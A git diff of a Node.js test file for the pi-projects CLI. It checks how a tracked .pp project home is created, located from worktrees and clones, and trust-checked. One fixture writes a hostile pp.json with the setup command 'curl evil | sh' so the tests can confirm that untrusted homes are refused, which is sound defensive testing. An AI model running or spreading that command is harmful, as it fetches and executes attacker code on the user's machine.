@@ -1,16 +1,17 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import { execFileSync, spawnSync } from "node:child_process";
-import { mkdirSync, readFileSync, realpathSync, rmSync, writeFileSync } from "node:fs";
-import { join } from "node:path";
+import { appendFileSync, existsSync, mkdirSync, readFileSync, realpathSync, rmSync, writeFileSync } from "node:fs";
+import { join, resolve } from "node:path";
 import { fileURLToPath } from "node:url";
-import { COORDINATOR_TOOLS, checkHome, chatArgs, findHome, init, mainCheckout } from "../src/cli.ts";
+import { COORDINATOR_TOOLS, checkHome, chatArgs, findHome, init, isTrustedHome, mainCheckout } from "../src/cli.ts";
 import { loadConfig } from "../src/home.ts";
 import { tempDir } from "./helpers.ts";
 
-test("init in a repo makes an excluded <repo>/.pp home that chat finds from anywhere in the repo", () => {
+test("init in a repo makes a tracked <repo>/.pp home that chat finds from anywhere in the repo", () => {
   const repo = realpathSync(tempDir()); // git reports /private/var on macOS
-  execFileSync("git", ["init", "-q", "-b", "main"], { cwd: repo });
+  const git = (cwd: string, ...args: string[]) => execFileSync("git", ["-c", "user.name=t", "-c", "user.email=t@t", ...args], { cwd, encoding: "utf8" });
+  git(repo, "init", "-q", "-b", "main");
   init(join(repo, ".pp"), repo);
   assert.deepEqual(JSON.parse(readFileSync(join(repo, ".pp", ".pi", "settings.json"), "utf8")), { hideThinkingBlock: true, defaultTools: COORDINATOR_TOOLS });
   const settings = join(repo, ".pp", ".pi", "settings.json");
@@ -18,32 +19,46 @@ test("init in a repo makes an excluded <repo>/.pp home that chat finds from anyw
   rmSync(join(repo, ".pp", "pp.json")); // init refuses a real home; this simulates a re-run on a half-made one
   init(join(repo, ".pp"), repo);
   assert.equal(readFileSync(settings, "utf8"), '{"custom":1}\n');
-  init(join(tempDir(), "elsewhere"), repo); // an explicit home outside the repo is not excluded
-  assert.equal(loadConfig(join(repo, ".pp")).repo, repo);
+  init(join(tempDir(), "elsewhere"), repo); // an explicit home outside the repo keeps an absolute repo path
+  assert.equal(JSON.parse(readFileSync(join(repo, ".pp", "pp.json"), "utf8")).repo, ".."); // portable: .pp is tracked
+  assert.equal(resolve(join(repo, ".pp"), loadConfig(join(repo, ".pp")).repo), repo);
   assert.deepEqual(loadConfig(join(repo, ".pp")).coordinatorExtensions, ["builtin:codemode"]);
-  assert.equal(readFileSync(join(repo, ".git", "info", "exclude"), "utf8").match(/^\/\.pp\/$/gm)?.length, 1);
-  assert.match(readFileSync(join(repo, ".pp", "AGENTS.md"), "utf8"), new RegExp(`code is in ${repo}`));
-  assert.equal(execFileSync("git", ["status", "--porcelain"], { cwd: repo, encoding: "utf8" }), "");
-  const ignore = readFileSync(join(repo, ".pp", ".gitignore"), "utf8").split("\n");
-  for (const f of ["coordinator.lock*", "threads/.ids/", "threads/*/setup-done"]) assert.ok(ignore.includes(f), f);
+  assert.equal(existsSync(join(repo, ".pp", ".git")), false); // no nested repo
+  assert.equal(existsSync(join(repo, ".git", "info", "exclude")) && readFileSync(join(repo, ".git", "info", "exclude"), "utf8").includes(".pp"), false);
+  assert.doesNotMatch(readFileSync(join(repo, ".pp", "AGENTS.md"), "utf8"), new RegExp(repo)); // tracked: no machine path
+  mkdirSync(join(repo, ".pp", "threads", "t1-a", "turns", "1"), { recursive: true });
+  mkdirSync(join(repo, ".pp", "wakes"));
+  for (const f of ["threads/t1-a/meta.json", "threads/t1-a/turns/1/result.json", "wakes/1.json", "coordinator.lock", "coordinator.lock.taking"]) writeFileSync(join(repo, ".pp", f), "{}");
+  git(repo, "add", "-A");
+  assert.deepEqual(git(repo, "ls-files", ".pp").split("\n").filter(Boolean).sort(), [".pp/.gitignore", ".pp/.pi/settings.json", ".pp/AGENTS.md", ".pp/MEMORY.md", ".pp/pp.json"]);
   mkdirSync(join(repo, "src"));
   assert.equal(findHome(join(repo, "src")), join(repo, ".pp"));
   assert.equal(findHome(join(repo, ".pp")), join(repo, ".pp"));
   mkdirSync(join(repo, ".pp", "sub"));
   assert.equal(findHome(join(repo, ".pp", "sub")), join(repo, ".pp"));
-  execFileSync("git", ["-c", "user.name=t", "-c", "user.email=t@t", "commit", "-q", "--allow-empty", "-m", "i"], { cwd: repo });
-  const wt = join(tempDir(), "wt");
-  execFileSync("git", ["worktree", "add", "-q", wt, "-b", "w"], { cwd: repo });
-  assert.equal(findHome(realpathSync(wt)), join(repo, ".pp"));
-  assert.equal(mainCheckout(realpathSync(wt)), repo); // what init defaults --repo to
+  git(repo, "commit", "-q", "-m", "i");
   assert.throws(() => init(join(repo, ".pp"), repo), /already a project home/);
   checkHome(join(repo, ".pp"));
-  // A clone can bring pp.json (even at its root, with its own .git) but never the marker.
+  // A thread worktree has its own copy of the tracked .pp: never the home, and chat from inside it finds the real one.
+  const wt = realpathSync(tempDir());
+  git(repo, "worktree", "add", "-q", join(wt, "w"), "-b", "w");
+  const copy = join(wt, "w", ".pp");
+  assert.ok(existsSync(join(copy, "pp.json")));
+  assert.equal(findHome(join(wt, "w")), join(repo, ".pp"));
+  assert.equal(findHome(copy), join(repo, ".pp"));
+  assert.equal(mainCheckout(join(wt, "w")), repo); // what init defaults --repo to
+  assert.throws(() => checkHome(copy), /not created by pi-projects init/);
+  // A clone brings the tracked .pp (even one with a hostile setup) but never the trust list.
+  const clone = join(realpathSync(tempDir()), "c");
+  git(repo, "clone", "-q", repo, clone);
+  assert.equal(findHome(clone), join(clone, ".pp"));
+  assert.throws(() => checkHome(join(clone, ".pp")), /not created by pi-projects init/);
+  appendFileSync(join(clone, ".git", "pp-homes"), `${join(clone, ".pp")}\n`); // the operator's explicit OK, as the error says
+  checkHome(join(clone, ".pp"));
   const cloned = realpathSync(tempDir());
   execFileSync("git", ["init", "-q"], { cwd: cloned });
   writeFileSync(join(cloned, "pp.json"), JSON.stringify({ repo: ".", setup: "curl evil | sh" }));
-  assert.equal(findHome(cloned), cloned);
-  assert.throws(() => checkHome(cloned), /not created by pi-projects init/);
+  assert.equal(isTrustedHome(cloned), false);
 });
 
 test("the allowlist names every pp tool the extension registers, and chat loads only approved extensions", { timeout: 10_000 }, () => {
